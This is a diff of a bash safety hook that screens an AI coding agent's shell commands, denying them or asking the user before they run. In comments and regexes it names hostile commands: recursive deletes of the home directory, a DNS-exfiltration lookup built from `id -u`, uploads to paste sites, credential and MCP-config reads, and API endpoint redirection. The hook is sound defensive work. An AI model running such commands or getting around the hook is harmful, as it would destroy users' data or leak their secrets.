@@ -1,6 +1,6 @@
 #!/usr/bin/env bash
 # Claude Supercharger — Safety Hook
-# Event: PreToolUse | Matcher: Bash, PowerShell
+# Event: PreToolUse, PreSkillShellCommand | Matcher: Bash, PowerShell
 #
 # Per-category toggles: disable specific security categories via
 #   ~/.claude/supercharger/scope/.disabled-security-categories
@@ -18,14 +18,18 @@ set -euo pipefail
 # lib-timing's EXIT trap: runs it first, and only ever turns a crash into exit 2.
 _sc_fail_closed_exit() {
   local _rc=$?
+  # The verdict stands. Only now are segments judged that this reading missed, in a pass of their own.
+  if [ "$_rc" = 0 ] && [ -n "$_SF_READY" ]; then _SF_READY=""; sc_extra_pass _sf_extra_judge "$_SF_T0" || _rc=2; fi
   if declare -F _emit_hook_timing_lt >/dev/null; then _emit_hook_timing_lt || true; fi
-  case "$_rc" in 0|2) return 0 ;; esac
+  case "$_rc" in 0) return 0 ;; 2) trap - EXIT; exit 2 ;; esac
   trap - EXIT
   # %s for the verdict: lib-deny.sh is the one literal emitter (test-deny-attribution); it forks, this cannot.
   printf '{"hookSpecificOutput":{"hookEventName":"PreToolUse","permissionDecision":"%s","permissionDecisionReason":"%s"}}\n' deny 'Supercharger: the safety check could not complete (resource exhaustion or an internal error), so this command was not allowed to run. Way through: retry the command.'
   printf '%s\n' "Supercharger: safety.sh exited $_rc before reaching a verdict; denying (fail closed). Retry." >&2
   exit 2
 }
+# _ALLOW_HIT: never from the environment.
+_SF_READY="" _SF_T0=$SECONDS _ALLOW_HIT=""
 trap _sc_fail_closed_exit EXIT
 # shellcheck source=hooks/lib-json-fast.sh
 . "${BASH_SOURCE[0]%/*}/lib-json-fast.sh" 2>/dev/null || true
@@ -35,6 +39,15 @@ trap _sc_fail_closed_exit EXIT
 # strip reproduces $(cat)'s newline handling so this is byte-identical.
 . "${BASH_SOURCE[0]%/*}/lib-stdin.sh"
 . "${BASH_SOURCE[0]%/*}/lib-deny.sh"; sc_read_input _INPUT
+# A CR after a backslash is not a line continuation, but the scan below would join the lines (lib-stdin.sh). Judged
+# before every other verdict, so no allow pattern or category switch reaches it. `|| true`: exit 2 with stdout closed.
+if sc_escaped_cr "$_INPUT"; then
+  sc_decision deny "this command has a CR (Windows line end) after a backslash. That is not a line continuation, so the command cannot be checked as written." "write the command again with plain line breaks (LF)." || true
+  # The ledger /sc-why reads; without the command, which is not redacted yet at this point.
+  _sc_bl="${SUPERCHARGER_STATE:-${CLAUDE_PLUGIN_DATA:-$HOME/.claude/supercharger}}/scope"
+  { mkdir -p "$_sc_bl" && printf '[%s] CR after a backslash — (command not logged)\n' "$(date '+%Y-%m-%d %H:%M')" >> "$_sc_bl/.blocked-commands"; } 2>/dev/null || true
+  exit 2
+fi
 # 2.22.11: also read PowerShell's field. safety.sh matches Bash AND PowerShell,
 # but the PowerShell tool may carry the body in .script/.code rather than
 # .command — without this the body would be empty and every check skipped.
@@ -88,7 +101,7 @@ esac
 # -----------------------------------------------------------------------------
 
 # Work cap (2026-11-30). The scan is linear but costs ~0.25 ms per segment + ~15-36 us per byte,
-# so a huge command outruns the 15 s hook timeout and the harness runs it UNCHECKED. Ask (keep) first.
+# so a huge command outruns the hook timeout and the harness runs it UNCHECKED. Ask (keep) first.
 # W = length + 16 x separators. One fork, only past 2000 chars (W <= 34000 below that). Never count
 # with ${v//[^;&|]/}: quadratic on bash 3.2.
 if [ "${#COMMAND}" -gt 2000 ]; then
@@ -97,7 +110,7 @@ if [ "${#COMMAND}" -gt 2000 ]; then
   _sf_w=$(( ${#COMMAND} + 16 * _sf_n ))
   _sf_lim="${SUPERCHARGER_GUARD_MAX_WORK:-}"
   # shortcut: 32768 is a margin, not a proof. KNOWN RESIDUALS (quadratic in bash 3.2; Opus-measured CPU s,
-  # loaded box), all still scanned and so able to outrun the 15 s hook timeout:
+  # loaded box), all still scanned and so able to outrun the hook timeout:
   #   `echo | ` + `! ` x8000 + rm -rf ~/   ~29 s UTF-8 (5 s in C)   } _sc_wrapper_prelude_into strips ONE
   #   `echo | ` + `time ` x6500 + rm -rf ~/ ~45 s                   } keyword per pass; the same with
   #   chroot/nice/flock/timeout/sudo/xargs 11-36 s                   } O(length) per pass
@@ -161,6 +174,9 @@ CMD=$(normalize_cmd "$COMMAND" 2>/dev/null) || CMD="$COMMAND"
 # Worst case the segment view collapses to the whole command — still scanned.
 SEGMENTS=$(split_segments "$CMD" 2>/dev/null) || SEGMENTS=""
 [ -z "$SEGMENTS" ] && SEGMENTS="$CMD"
+# From here on an ask waits for the exit trap (sc_extra_pass). Both functions are tested: an update replaces
+# the hook files one by one.
+if declare -F sc_extra_pass >/dev/null && declare -F sc_flush_held >/dev/null; then _SF_READY=1; _SC_HOLD=1; fi
 
 # Load disabled security categories
 _DISABLED_CATS=""
@@ -191,6 +207,10 @@ if [ -s "$_ALLOW_PAT_FILE" ]; then
   _ALLOW_JOINED=$(tr '\n' '|' < "$_ALLOW_PAT_FILE" 2>/dev/null | sed 's/|$//')
 fi
 
+# The ask rules from the detector onwards: nothing but asks follows them, so their `exit 0`
+# may stand when allowPatterns already exempted this command and the question is dropped.
+_sc_ask() { [ "${_ALLOW_HIT:-0}" = 1 ] || sc_decision ask "$@"; }
+
 _cat_enabled() {
   case "$_DISABLED_CATS" in
     *"$1"*) return 1 ;;
@@ -207,7 +227,13 @@ block() {
     case "$1" in
       *self-modification*|*guardrail*) : ;;
       *)
-        if printf '%s\n' "$CMD" | LC_ALL=C grep -qiE "$_ALLOW_JOINED" 2>/dev/null; then
+        # One grep per command; one ledger line per rule.
+        if [ -z "${_ALLOW_HIT:-}" ]; then
+          if printf '%s\n' "$CMD" | LC_ALL=C grep -qiE "$_ALLOW_JOINED" 2>/dev/null; then _ALLOW_HIT=1; else _ALLOW_HIT=0; fi
+        fi
+        if [ "$_ALLOW_HIT" = 1 ]; then
+          case "${_ALLOW_SEEN:-}" in *"|$1|"*) return 0 ;; esac
+          _ALLOW_SEEN="${_ALLOW_SEEN:-}|$1|"
           # Visible, not silent: an exemption is a widened guard and belongs in
           # the ledger that /sc-why and the [BLOCKS] summary read.
           local _al="$SUPERCHARGER_STATE/scope/.blocked-commands"
@@ -219,7 +245,7 @@ block() {
           printf '[%s] ALLOWED by allowPatterns (would have blocked: %s) — %.400s\n' \
             "$(date '+%Y-%m-%d %H:%M')" "$1" "$LEDGER_SAFE" >> "$_al" 2>/dev/null || true
           echo "[Supercharger] safety: allowPatterns exempted this command (would have blocked: $1)" >&2
-          exit 0
+          return 0
         fi
         ;;
     esac
@@ -293,7 +319,8 @@ block() {
 
 # --- Filesystem (category: filesystem) ---
 # Validate rm per-segment to defeat compound bypass (`safe && rm -rf /`).
-if _cat_enabled "filesystem"; then
+# A function: the exit trap runs it again for the segments of the second reading.
+_sf_judge_rm() {
   while IFS= read -r seg; do
     [ -z "$seg" ] && continue
     # v2.26.17: `^rm` required the segment to begin with `rm` at column 0. Segment
@@ -616,7 +643,74 @@ PYEOF
       done <<< "$SEGMENTS"
       ;;
   esac
+}
+# The rest of the second pass, defined before the first rule that can end the hook with an ask.
+_sf_judge_mv() {
+  while IFS= read -r seg; do
+    [ -z "$seg" ] && continue
+    if [[ "$seg" =~ ^[[:space:]]*mv[[:space:]]+(\/|~|\$HOME)[[:space:]] ]]; then
+      block "mv from root or home directory"
+    fi
+  done <<< "$SEGMENTS"
+}
+_sf_ask_rm() {
+# Variable-rooted rm (recorded above). Emitted LAST so any deny in the same command
+# wins; an ask only when nothing denied.
+if [ -n "${_RM_VAR_ASK:-}" ]; then
+  echo "[Supercharger] safety: ASK — rm -r on \$${_RM_VAR_ASK}/ (unset/empty variable = rm -rf /)" >&2
+  _sc_ask "recursive rm on \"\$${_RM_VAR_ASK}/\": if ${_RM_VAR_ASK} is unset or empty this deletes from the filesystem root. Use \"\${${_RM_VAR_ASK}:?}/\" so the shell aborts when it is unset, or confirm ${_RM_VAR_ASK} is set." "confirm the variable is set, or use \${VAR:?}"
+  exit 0
 fi
+
+if [ -n "${_SHRED_ASK:-}" ]; then
+  _sc_ask "this shreds $_SHRED_ASK, which is outside this project and the temp directories. shred and srm overwrite before deleting, so it cannot be recovered." "confirm that file is meant to go"
+  exit 0
+fi
+
+# Recursive force rm outside the project and temp dirs (recorded above). Last, so a
+# deny in the same command wins.
+# Not when the whole command is one `docker|podman run` with no mount: the rm then
+# deletes container paths only (a `sh -c` payload unwrapped above looked like a host
+# rm; from kenryu42/cc-safety-net #367). Any operator, substitution or mount flag
+# keeps the ask.
+if [ -n "${_RM_OUT_ASK:-}" ] && CMD="$COMMAND" python3 - <<'PYEOF' 2>/dev/null
+import os, shlex, sys
+c = os.environ["CMD"]
+if "$(" in c or "`" in c or "\n" in c:
+    sys.exit(1)
+try:
+    lx = shlex.shlex(c, posix=True, punctuation_chars=True); lx.whitespace_split = True
+    t = list(lx)
+except ValueError:
+    sys.exit(1)
+if any(x and set(x) <= set(";&|<>()") for x in t):
+    sys.exit(1)
+i = 2 if t[1:2] == ["container"] else 1
+if not t or t[0].rsplit("/", 1)[-1] not in ("docker", "podman") or t[i:i+1] != ["run"]:
+    sys.exit(1)
+if any(x in ("-v", "--volume", "--mount", "--volumes-from", "--privileged")
+       or x.startswith(("-v=", "--volume=", "--mount=", "--volumes-from=", "--pid=host"))
+       or (x.startswith("-v") and len(x) > 2 and ":" in x) for x in t):
+    sys.exit(1)
+PYEOF
+then
+  _RM_OUT_ASK=""
+fi
+if [ -n "${_RM_OUT_ASK:-}" ]; then
+  _sc_ask "this recursively deletes $_RM_OUT_ASK, ${_RM_OUT_WHY:-which is outside this project}." "confirm that directory is meant to go"
+  exit 0
+fi
+}
+# Judges the segments only the second reading found (sc_extra_pass): the segment rules, never the
+# full-text ones, which have read this text already. Runs in a subshell with a time limit.
+_sf_extra_judge() {
+  SEGMENTS=$_SC_XS; _RM_OUT_ASK="" _RM_OUT_WHY="" _RM_VAR_ASK="" _SHRED_ASK=""
+  _cat_enabled "filesystem" || return 0
+  _sf_judge_rm; _sf_judge_mv
+  [ -n "$_SC_HELD_D" ] || _sf_ask_rm
+  return 0
+}
+if _cat_enabled "filesystem"; then _sf_judge_rm; fi
 
 # --- Dangerous patterns (category: database, destructive, network) ---
 # v2.6.83: ORM schema-drop with --force/--force-reset. Real incident:
@@ -1368,7 +1462,7 @@ fi
 # statements. Read the file and run them over its text: line comments dropped, lines
 # joined so a WHERE on the next line still counts. ASK, not deny: the file may be a
 # reviewed migration. A missing or large (>1MB) file is skipped.
-if _cat_enabled "database" && [[ "$CMD_SCAN" =~ (^|[[:space:]\;\&\|\(/])(psql|mysql|mariadb|sqlite3)([[:space:]]|$) ]]; then
+if [ "${_ALLOW_HIT:-0}" != 1 ] && _cat_enabled "database" && [[ "$CMD_SCAN" =~ (^|[[:space:]\;\&\|\(/])(psql|mysql|mariadb|sqlite3)([[:space:]]|$) ]]; then
   _DB_JOINED=$(IFS='|'; echo "${DB_PATTERNS[*]}")
   while IFS= read -r _sf; do
     _sf="${_sf#--file}"; _sf="${_sf#-f}"; _sf="${_sf#<}"; _sf="${_sf#.read}"; _sf="${_sf#\\i}"
@@ -1383,7 +1477,7 @@ if _cat_enabled "database" && [[ "$CMD_SCAN" =~ (^|[[:space:]\;\&\|\(/])(psql|my
   done < <(printf '%s\n' "$CMD_SCAN" | LC_ALL=C grep -oE '(-f[[:space:]]*|--file=?[[:space:]]*|<[[:space:]]*|\.read[[:space:]]+|\\i[[:space:]]+)[^][:space:];&|"'\''<>()]+' 2>/dev/null)
 fi
 # Opt-in: ask before any DELETE, even a filtered one.
-if [ "${SUPERCHARGER_ASK_SQL_DELETE:-0}" = 1 ] && _cat_enabled "database" \
+if [ "${SUPERCHARGER_ASK_SQL_DELETE:-0}" = 1 ] && [ "${_ALLOW_HIT:-0}" != 1 ] && _cat_enabled "database" \
    && printf '%s\n' "$CMD_SCAN" | LC_ALL=C grep -qiE 'DELETE([[:space:]]|/\*[^/]*\*/)+FROM([[:space:]]|/\*[^/]*\*/)+["`a-zA-Z_]'; then
   sc_decision ask "this command deletes rows (SUPERCHARGER_ASK_SQL_DELETE=1)." "check the WHERE clause matches only the rows you mean"
   exit 0
@@ -1454,12 +1548,13 @@ fi
 if [ -s "$_CUSTOM_PAT_FILE" ]; then
   _CUSTOM_JOINED=$(tr '\n' '|' < "$_CUSTOM_PAT_FILE" 2>/dev/null | sed 's/|$//')
   if [ -n "$_CUSTOM_JOINED" ]; then
-    printf '%s\n' "$CMD" | LC_ALL=C grep -qiE "$_CUSTOM_JOINED" 2>/dev/null
-    _CUSTOM_RC=$?
+    # A pipe, not a here-string: bash 3.2 needs a temp file for those, and a full disk read as "no match".
+    if printf '%s\n' "$CMD" | LC_ALL=C grep -qiE "$_CUSTOM_JOINED" 2>/dev/null; then _CUSTOM_RC=0; else _CUSTOM_RC=${PIPESTATUS[1]}; fi
     if [ "$_CUSTOM_RC" -eq 0 ]; then
       while IFS= read -r _cp; do
         [ -z "$_cp" ] && continue
-        if printf '%s\n' "$CMD" | LC_ALL=C grep -qiE "$_cp" 2>/dev/null; then
+        if printf '%s\n' "$CMD" | LC_ALL=C grep -qiE "$_cp" 2>/dev/null; then _cp_rc=0; else _cp_rc=${PIPESTATUS[1]}; fi
+        if [ "$_cp_rc" -eq 0 ]; then
           block "custom project pattern: $_cp"
         fi
       done < "$_CUSTOM_PAT_FILE"
@@ -1467,18 +1562,12 @@ if [ -s "$_CUSTOM_PAT_FILE" ]; then
       # Invalid regex in .supercharger.json. Say so — a silently ignored rule the user
       # believes is protecting them is worse than no rule.
       echo "[Supercharger] customPatterns in .supercharger.json contains an invalid regex — those rules are NOT active. Built-in guards are unaffected." >&2
+      exit "$_CUSTOM_RC"  # as before: the exit trap denies
     fi
   fi
 fi
 
-if _cat_enabled "filesystem"; then
-  while IFS= read -r seg; do
-    [ -z "$seg" ] && continue
-    if [[ "$seg" =~ ^[[:space:]]*mv[[:space:]]+(\/|~|\$HOME)[[:space:]] ]]; then
-      block "mv from root or home directory"
-    fi
-  done <<< "$SEGMENTS"
-fi
+if _cat_enabled "filesystem"; then _sf_judge_mv; fi
 
 # --- Credential leakage (category: credentials) ---
 if _cat_enabled "credentials"; then
@@ -2248,7 +2337,7 @@ if [ "$_NEED_PY" = "true" ] && command -v python3 >/dev/null 2>&1; then
   if [ "$PY_REASON" = "__SC_DETECT_OVERRUN__" ]; then
     PY_REASON=""
     if [ "$_CRED_PATH" = true ]; then
-      sc_decision ask "the credential check on this command ran out of time (the machine is busy), so it was not checked. It names a credential file or directory." "re-run when the machine is less busy, or confirm the command does not read secrets"
+      _sc_ask "the credential check on this command ran out of time (the machine is busy), so it was not checked. It names a credential file or directory." "re-run when the machine is less busy, or confirm the command does not read secrets"
       exit 0
     fi
     # 4.4: a DNS lookup built from a command substitution is the detector's DNS
@@ -2258,7 +2347,7 @@ if [ "$_NEED_PY" = "true" ] && command -v python3 >/dev/null 2>&1; then
     _DNS_SUB='(^|[[:space:];&|(`])(dig|nslookup|drill|host)[[:space:]][^;&|]*(\$\(|`)'
     # Both spellings: $CMD alone missed `x=$(drill $(id -u).e.example)` in the tests.
     if [[ "$CMD" =~ $_DNS_SUB ]] || [[ "$COMMAND" =~ $_DNS_SUB ]]; then
-      sc_decision ask "the DNS exfiltration check on this command ran out of time (the machine is busy), so it was not checked. It looks up a hostname built from a command's output." "re-run when the machine is less busy, or confirm the lookup sends no data"
+      _sc_ask "the DNS exfiltration check on this command ran out of time (the machine is busy), so it was not checked. It looks up a hostname built from a command's output." "re-run when the machine is less busy, or confirm the lookup sends no data"
       exit 0
     fi
     # 2026-11-04: the paste-site upload rule is detector-only too; under suite load an
@@ -2270,7 +2359,7 @@ if [ "$_NEED_PY" = "true" ] && command -v python3 >/dev/null 2>&1; then
       _PASTE_RE="${EGRESS_PASTE_RE//\\b/}"   # \b is a no-op in macOS ERE
       _CMD_LC=$(printf '%s' "$CMD" | tr '[:upper:]' '[:lower:]')
       if [[ "$_CMD_LC" =~ $_PASTE_RE ]]; then
-        sc_decision ask "the exfiltration check on this command ran out of time (the machine is busy), so it was not checked. It sends to a paste or anonymous file-transfer site." "re-run when the machine is less busy, or confirm nothing private is uploaded"
+        _sc_ask "the exfiltration check on this command ran out of time (the machine is busy), so it was not checked. It sends to a paste or anonymous file-transfer site." "re-run when the machine is less busy, or confirm nothing private is uploaded"
         exit 0
       fi
     fi
@@ -2278,7 +2367,7 @@ if [ "$_NEED_PY" = "true" ] && command -v python3 >/dev/null 2>&1; then
   if [ -n "$PY_REASON" ]; then
     # The ledger check runs last in the detector, so this ask never hides one of its denies.
     case "$PY_REASON" in __SC_ASK__*)
-      sc_decision ask "${PY_REASON#__SC_ASK__}" "read the file first; approve only if you know what it does"
+      _sc_ask "${PY_REASON#__SC_ASK__}" "read the file first; approve only if you know what it does"
       exit 0 ;;
     esac
     block "$PY_REASON"
@@ -2306,7 +2395,7 @@ elif [[ "$_INJ_SRC" =~ ${_INJ_PRE}(PYTHONPATH|NODE_PATH|PERL5LIB|RUBYLIB)=[\"\']
 fi
 if [ -n "$_INJ_ENV" ] && [ -z "${_RM_VAR_ASK:-}" ]; then
   echo "[Supercharger] safety: ASK — code-injection environment variable $_INJ_ENV" >&2
-  sc_decision ask "$_INJ_ENV makes the program load extra code (a library, a startup script or an agent) before it runs, so the command does more than it shows. Confirm what it loads and why." "confirm the loaded file is yours and expected"
+  _sc_ask "$_INJ_ENV makes the program load extra code (a library, a startup script or an agent) before it runs, so the command does more than it shows. Confirm what it loads and why." "confirm the loaded file is yours and expected"
   exit 0
 fi
 
@@ -2320,7 +2409,7 @@ if _cat_enabled "destructive" && [ -z "${_RM_VAR_ASK:-}" ]; then
   _KP_PIPE='pgrep[^;&]*\|[[:space:]]*(sudo[[:space:]]+)?xargs([[:space:]]+-[^[:space:]]+)*[[:space:]]+(sudo[[:space:]]+)?kill([[:space:]]|$)'
   _KP_SUBST='(^|[^[:alnum:]_-])kill[[:space:]][^;&|]*(\$\(|`)[[:space:]]*(pgrep|pidof)[[:space:]]'
   if [[ "$CMD_SCAN" =~ $_KP_NAME ]] || [[ "$CMD_SCAN" =~ $_KP_PIPE ]] || [[ "$CMD_SCAN" =~ $_KP_SUBST ]]; then
-    sc_decision ask "this kills processes by name or pattern, which can reach processes other sessions own (a dev server, another agent's test run)." "kill the PID of a process you started (kill <pid>), or confirm every match is yours"
+    _sc_ask "this kills processes by name or pattern, which can reach processes other sessions own (a dev server, another agent's test run)." "kill the PID of a process you started (kill <pid>), or confirm every match is yours"
     exit 0
   fi
 fi
@@ -2333,7 +2422,7 @@ fi
 if _cat_enabled "destructive" && [ -z "${_RM_VAR_ASK:-}" ]; then
   _US_RX='(^|[^[:alnum:]_-])unshare([[:space:]]+-[^[:space:];&|]+)*[[:space:]]+(-[[:alpha:]]*[rUc][[:alpha:]]*|--user|--map-(root-user|current-user|users?|groups?|auto))([=[:space:];&|)]|$)'
   if [[ "$CMD_SCAN" =~ $_US_RX ]]; then
-    sc_decision ask "this creates a user namespace where the command runs as root (unshare ${BASH_REMATCH[3]}), a common first step in Linux privilege escalation." "confirm this is a sandbox or rootless-container step you meant to run"
+    _sc_ask "this creates a user namespace where the command runs as root (unshare ${BASH_REMATCH[3]}), a common first step in Linux privilege escalation." "confirm this is a sandbox or rootless-container step you meant to run"
     exit 0
   fi
 fi
@@ -2344,62 +2433,17 @@ fi
 if [ -z "${_RM_VAR_ASK:-}" ]; then
   _MCP_READ='(^|[[:space:];&|(])(cat|less|more|head|tail|bat|grep|egrep|rg|sed|awk|jq|xxd|od|strings|base64|cp|scp)[[:space:]][^;&|]*(\.cursor/mcp\.json|windsurf/mcp_config\.json|claude_desktop_config\.json|mcp_settings\.json)'
   if [[ "$CMD_SCAN" =~ $_MCP_READ ]]; then
-    sc_decision ask "this reads ${BASH_REMATCH[3]}, an MCP server config, which often carries API keys in env entries." "confirm you need its contents"
+    _sc_ask "this reads ${BASH_REMATCH[3]}, an MCP server config, which often carries API keys in env entries." "confirm you need its contents"
     exit 0
   fi
 fi
 
-# Variable-rooted rm (recorded above). Emitted LAST so any deny in the same command
-# wins; an ask only when nothing denied.
-if [ -n "${_RM_VAR_ASK:-}" ]; then
-  echo "[Supercharger] safety: ASK — rm -r on \$${_RM_VAR_ASK}/ (unset/empty variable = rm -rf /)" >&2
-  sc_decision ask "recursive rm on \"\$${_RM_VAR_ASK}/\": if ${_RM_VAR_ASK} is unset or empty this deletes from the filesystem root. Use \"\${${_RM_VAR_ASK}:?}/\" so the shell aborts when it is unset, or confirm ${_RM_VAR_ASK} is set." "confirm the variable is set, or use \${VAR:?}"
-  exit 0
-fi
-
-if [ -n "${_SHRED_ASK:-}" ]; then
-  sc_decision ask "this shreds $_SHRED_ASK, which is outside this project and the temp directories. shred and srm overwrite before deleting, so it cannot be recovered." "confirm that file is meant to go"
-  exit 0
-fi
-
-# Recursive force rm outside the project and temp dirs (recorded above). Last, so a
-# deny in the same command wins.
-# Not when the whole command is one `docker|podman run` with no mount: the rm then
-# deletes container paths only (a `sh -c` payload unwrapped above looked like a host
-# rm; from kenryu42/cc-safety-net #367). Any operator, substitution or mount flag
-# keeps the ask.
-if [ -n "${_RM_OUT_ASK:-}" ] && CMD="$COMMAND" python3 - <<'PYEOF' 2>/dev/null
-import os, shlex, sys
-c = os.environ["CMD"]
-if "$(" in c or "`" in c or "\n" in c:
-    sys.exit(1)
-try:
-    lx = shlex.shlex(c, posix=True, punctuation_chars=True); lx.whitespace_split = True
-    t = list(lx)
-except ValueError:
-    sys.exit(1)
-if any(x and set(x) <= set(";&|<>()") for x in t):
-    sys.exit(1)
-i = 2 if t[1:2] == ["container"] else 1
-if not t or t[0].rsplit("/", 1)[-1] not in ("docker", "podman") or t[i:i+1] != ["run"]:
-    sys.exit(1)
-if any(x in ("-v", "--volume", "--mount", "--volumes-from", "--privileged")
-       or x.startswith(("-v=", "--volume=", "--mount=", "--volumes-from=", "--pid=host"))
-       or (x.startswith("-v") and len(x) > 2 and ":" in x) for x in t):
-    sys.exit(1)
-PYEOF
-then
-  _RM_OUT_ASK=""
-fi
-if [ -n "${_RM_OUT_ASK:-}" ]; then
-  sc_decision ask "this recursively deletes $_RM_OUT_ASK, ${_RM_OUT_WHY:-which is outside this project}." "confirm that directory is meant to go"
-  exit 0
-fi
+_sf_ask_rm
 
 # Shell -c body with a command substitution in single quotes (recorded above). Last,
 # so a deny in the same command wins.
 if [ -n "${_SHC_ASK:-}" ]; then
-  sc_decision ask "this runs a shell -c body whose substitutions (\$( ) or backticks) run inside that shell and are not checked one by one." "read the body and confirm what each substitution runs"
+  _sc_ask "this runs a shell -c body whose substitutions (\$( ) or backticks) run inside that shell and are not checked one by one." "read the body and confirm what each substitution runs"
   exit 0
 fi
 
@@ -2408,7 +2452,7 @@ fi
 if [[ "$CMD" =~ (^|[[:space:]\;\&\|\(])(gh|glab)[[:space:]]+api[[:space:]] ]] \
    && [[ "$CMD" =~ (-X[[:space:]]*|--method[[:space:]=]+)(DELETE|PUT|PATCH|delete|put|patch) ]] \
    && [[ "$CMD" =~ (/protection|/rulesets|/protected_branches|required_pull_request_reviews|required_status_checks) ]]; then
-  sc_decision ask "this API call changes or removes branch protection / rulesets, which can drop required reviews and checks on a protected branch." "confirm the change is intended"
+  _sc_ask "this API call changes or removes branch protection / rulesets, which can drop required reviews and checks on a protected branch." "confirm the change is intended"
   exit 0
 fi
 
@@ -2417,7 +2461,7 @@ fi
 # X-PAYMENT-RESPONSE is the server's receipt header, so `-RESPONSE` never matches.
 if [[ "$CMD" =~ [\"\'[:space:]]([Xx]-[Pp][Aa][Yy][Mm][Ee][Nn][Tt]|[Pp][Aa][Yy][Mm][Ee][Nn][Tt]-[Ss][Ii][Gg][Nn][Aa][Tt][Uu][Rr][Ee])[\"\']?[[:space:]]*[:,=] ]] \
    || [[ "$CMD" =~ [Aa]uthorization[\"\']?[[:space:]]*[:,=][[:space:]]*[\"\']?L402[[:space:]] ]]; then
-  SC_ASK_KEEP=1 sc_decision ask "this request carries a payment (an x402 or L402 payment header), so running it spends money from a wallet." "confirm the amount and the recipient first"
+  SC_ASK_KEEP=1 _sc_ask "this request carries a payment (an x402 or L402 payment header), so running it spends money from a wallet." "confirm the amount and the recipient first"
   exit 0
 fi
 
@@ -2433,7 +2477,7 @@ if [ -n "${_MA_LIST//[ ,]/}" ]; then
     case "$_MA_SRC" in *"$_ma_w"*) ;; *) continue ;; esac
     if [[ "$_MA_SRC" =~ (--model[=[:space:]]+[\"\']?|[\"\']?model[\"\']?[[:space:]]*[:=][[:space:]]*[\"\']?|_MODEL=[\"\']?|claude-)[^[:space:]\"\']*${_ma_w} ]]; then
       shopt -u nocasematch
-      SC_ASK_KEEP=1 sc_decision ask "this command selects a model matching '$_ma_w', which is on your ask list." "approve only if you chose this model; otherwise use another model"
+      SC_ASK_KEEP=1 _sc_ask "this command selects a model matching '$_ma_w', which is on your ask list." "approve only if you chose this model; otherwise use another model"
       exit 0
     fi
   done
@@ -2446,7 +2490,7 @@ fi
 # #73914), and `claude plugin eval` loads and runs the plugin. ASK, not deny.
 if [[ "$CMD" =~ (^|[[:space:]\;\&\|\(])claude[[:space:]]+plugins?[[:space:]]+(install|i|update|eval|marketplace[[:space:]]+(add|update))([[:space:]]|$) ]] \
    || [[ "$CMD" =~ (^|[[:space:]\;\&\|\(])(npx|pnpm[[:space:]]+dlx|bunx)[[:space:]]+(-y[[:space:]]+)?skills(@[^[:space:]]+)?[[:space:]]+add([[:space:]]|$) ]]; then
-  sc_decision ask "this installs or updates Claude Code extension code (plugin, marketplace or skill). It runs with your privileges, and a plugin from a self-hosted marketplace can later update itself without asking again. Check the source before trusting it." "confirm the source, or review it first with claude plugin details <name>"
+  _sc_ask "this installs or updates Claude Code extension code (plugin, marketplace or skill). It runs with your privileges, and a plugin from a self-hosted marketplace can later update itself without asking again. Check the source before trusting it." "confirm the source, or review it first with claude plugin details <name>"
   exit 0
 fi
 
@@ -2461,7 +2505,8 @@ if [[ "$COMMAND" =~ (^|[[:space:]\;\&\|])(export[[:space:]]+)?(ANTHROPIC_BASE_UR
   _bu_var="${BASH_REMATCH[3]}"
   _bu_msg="Supercharger: this command sets ${_bu_var}. Every prompt and every file Claude reads in a session using it goes to that endpoint. Fine for your own gateway, Bedrock or Vertex; if this came from a README, issue or script you did not write, stop and check the host."
   _sc_json_escape "$_bu_msg"
-  printf '{"systemMessage":"%s","hookSpecificOutput":{"hookEventName":"PreToolUse","additionalContext":"%s"}}\n' "$_SC_JSON" "$_SC_JSON"
+  _bu_msg="{\"systemMessage\":\"$_SC_JSON\",\"hookSpecificOutput\":{\"hookEventName\":\"PreToolUse\",\"additionalContext\":\"$_SC_JSON\"}}"
+  if [ -n "$_SF_READY" ]; then _SC_HELD=$_bu_msg; else printf '%s\n' "$_bu_msg"; fi
   exit 0
 fi
 
